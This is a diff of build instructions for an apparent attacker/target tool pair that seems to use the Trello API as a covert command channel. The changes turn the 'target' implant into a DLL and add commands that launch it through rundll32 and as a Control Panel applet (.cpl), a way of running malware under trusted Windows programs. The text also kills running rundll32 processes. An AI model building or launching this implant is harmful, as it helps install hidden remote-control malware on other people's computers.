@@ -6,11 +6,20 @@ Shared sources (link into both binaries):
 
 --- MSVC ---
 cl /EHsc /std:c++17 attacker.cpp http_utils.cpp trello_api.cpp /link winhttp.lib
-cl /EHsc /std:c++17 target.cpp   http_utils.cpp trello_api.cpp /link winhttp.lib advapi32.lib
+cl /LD /EHsc /std:c++17 target.cpp http_utils.cpp trello_api.cpp /Fe:target.dll /link winhttp.lib advapi32.lib
 
 --- MinGW (g++) ---
 g++ -std=c++17 attacker.cpp http_utils.cpp trello_api.cpp -o attacker.exe -lwinhttp -static-libgcc -static-libstdc++ -static
-g++ -std=c++17 target.cpp   http_utils.cpp trello_api.cpp -o target.exe   -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static
+
+taskkill /IM rundll32.exe /F
+g++ -shared -std=c++17 -O2 target.cpp http_utils.cpp trello_api.cpp -o target.dll -lwinhttp -ladvapi32 -static-libgcc -static-libstdc++ -static -pthread
+copy target.dll target.cpl
+
+Run target DLL:
+  rundll32 target.dll,Start
+  rundll32 target.dll,CPlApplet
+  copy target.dll target.cpl
+  control target.cpl
 
 --- Cross-compile (x86_64-w64-mingw32) ---
 x86_64-w64-mingw32-g++ -std=c++17 -O2 target.cpp http_utils.cpp trello_api.cpp -o target.exe -lwinhttp -ladvapi32 -lws2_32 -pthread
